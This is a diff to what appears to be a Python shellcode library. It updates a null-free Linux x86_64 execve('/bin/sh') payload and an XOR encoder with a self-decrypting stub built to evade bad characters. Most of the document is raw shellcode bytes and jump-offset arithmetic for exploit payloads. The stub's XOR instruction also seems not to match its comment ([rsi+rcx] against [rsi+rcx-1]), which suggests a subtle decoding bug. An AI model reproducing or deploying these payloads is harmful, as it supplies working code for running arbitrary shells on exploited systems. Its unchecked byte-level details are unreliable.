@@ -22,19 +22,18 @@ __all__ = [
 # Linux x86_64 execve("/bin/sh", NULL, NULL)
 # Null-byte free (24 bytes)
 # Assembly:
-#   6a 42             push 0x42
+#   6a 3b             push 0x3b       ; sys_execve (59)
 #   58                pop rax
-#   fe c4             inc ah          ; rax = 0x142, avoids nulls
 #   48 99             cqo             ; rdx = 0
 #   52                push rdx
-#   48 bf 2f 62 69 6e 2f 2f 73 68     ; movabs rdi, '//bin/sh'
+#   48 bf 2f 62 69 6e 2f 2f 73 68     ; movabs rdi, '/bin//sh'
 #   57                push rdi
 #   54                push rsp
 #   5f                pop rdi         ; rdi = rsp
 #   48 31 f6          xor rsi, rsi    ; rsi = 0
 #   0f 05             syscall
 SHELLCODE_LINUX_X86_64 = (
-    b"\x6a\x42\x58\xfe\xc4\x48\x99\x52\x48\xbf\x2f\x62\x69\x6e\x2f\x2f\x73\x68"
+    b"\x6a\x3b\x58\x48\x99\x52\x48\xbf\x2f\x62\x69\x6e\x2f\x2f\x73\x68"
     b"\x57\x54\x5f\x48\x31\xf6\x0f\x05"
 )
 
@@ -134,18 +133,18 @@ def encode_xor(
     """Encode shellcode with a 1-byte XOR key and prepend a self-decrypting x86_64 stub.
 
     Decoder stub (x86_64 relative RIP loop):
-      eb 0b                   jmp short call_pop
-    decode_loop:
+      eb 0e                   jmp short call_pop    ; 0x02 + 14 -> 0x10 (avoids 0x0d)
+    decode_loop:                                    ; offset 0x02
       5e                      pop rsi
-      31 c9                   xor ecx, ecx
+      48 31 c9                xor rcx, rcx
       b1 <len>                mov cl, len
-    loop_body:
+    loop_body:                                      ; offset 0x08
       80 34 0e <key>          xor byte ptr [rsi + rcx - 1], key
-      e2 fa                   loop loop_body
-      eb 05                   jmp payload
-    call_pop:
-      e8 f0 ff ff ff          call decode_loop
-    payload:
+      e2 fa                   loop loop_body        ; 0x0e - 6 -> 0x08
+      eb 05                   jmp payload           ; 0x10 + 5 -> 0x15
+    call_pop:                                       ; offset 0x10
+      e8 ed ff ff ff          call decode_loop      ; 0x15 - 19 -> 0x02
+    payload:                                        ; offset 0x15
       <xor-encoded shellcode>
     """
     bad_set = set(badchars)
@@ -165,13 +164,13 @@ def encode_xor(
     encoded = bytes(b ^ key for b in payload_to_encode)
 
     stub = (
-        b"\xeb\x0b"                      # jmp short call_pop
+        b"\xeb\x0e"                      # jmp short call_pop
         b"\x5e"                          # decode_loop: pop rsi
-        b"\x31\xc9"                      # xor ecx, ecx
+        b"\x48\x31\xc9"                  # xor rcx, rcx
         b"\xb1" + bytes([length]) +      # mov cl, length
         b"\x80\x34\x0e" + bytes([key]) + # xor byte ptr [rsi + rcx - 1], key
         b"\xe2\xfa"                      # loop loop_body
         b"\xeb\x05"                      # jmp short payload
-        b"\xe8\xf0\xff\xff\xff"          # call_pop: call decode_loop
+        b"\xe8\xed\xff\xff\xff"          # call_pop: call decode_loop
     )
     return stub + encoded
